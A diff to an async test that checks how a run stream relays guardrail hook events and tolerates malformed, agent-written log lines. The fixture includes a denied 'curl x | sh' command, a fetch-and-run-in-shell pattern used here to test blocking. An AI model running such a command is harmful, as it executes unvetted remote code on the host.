@@ -286,7 +286,10 @@ async def test_the_floor_run_stream_sends_contract_frames_with_their_guardrails_
             {"hook": "pf-guard", "decision": "deny", "tool": "Bash", "command": "curl x | sh"},
             {"hook": "pf-judge", "outcome": "injection_flagged", "tool": "WebFetch",
              "probability": 0.95},
-        )) + "\n",
+        )) + "\n"
+        # Agent-written lines of any shape never end the stream (#220 review)
+        + '{"hook": "pf-judge", "outcome": ["injection_flagged"], "ts": 1' + "0" * 400 + "}\n"
+        + json.dumps({"type": "note", "text": "still here", "at": "not a date <b>"}) + "\n",
         encoding="utf-8",
     )
     await db_conn.execute("UPDATE codaf.runs SET run_folder = %s", (str(folder),))
@@ -309,12 +312,15 @@ async def test_the_floor_run_stream_sends_contract_frames_with_their_guardrails_
         ("f:2", "pf-guard", "$ curl x | sh", "hook_denied"),
         # A score in the block band is a block, whatever the record claims
         ("f:3", "pf-judge", "WebFetch", "judge_blocked"),
-        (events[3][0], "run_launched", "Sandbox started", None),
-        (events[4][0], "run_results",
+        ("f:4", "line", '{"hook":"pf-judge","outcome":["injection_flagged"]}', None),
+        ("f:5", "note", "still here", None),
+        (events[5][0], "run_launched", "Sandbox started", None),
+        (events[6][0], "run_results",
          "1 command blocked · 1 piece of content flagged, not blocked", "hook_denied"),
     ]
-    assert [e.seq for _, e in events][3:] == [int(events[3][0]), int(events[4][0])]
-    assert events[3][1].at  # rows carry their time; these lines have none
+    assert [e.seq for _, e in events][5:] == [int(events[5][0]), int(events[6][0])]
+    # Rows carry their time; a line's own time only when it is one
+    assert events[5][1].at and [e.at for _, e in events[:5]] == [""] * 5
     # The legacy frames stay on /api/runs/{id}/stream for the old UI
     assert frames[-1][1:] == ("run_end", {"run_id": "run-a", "state": "in_review"})
 
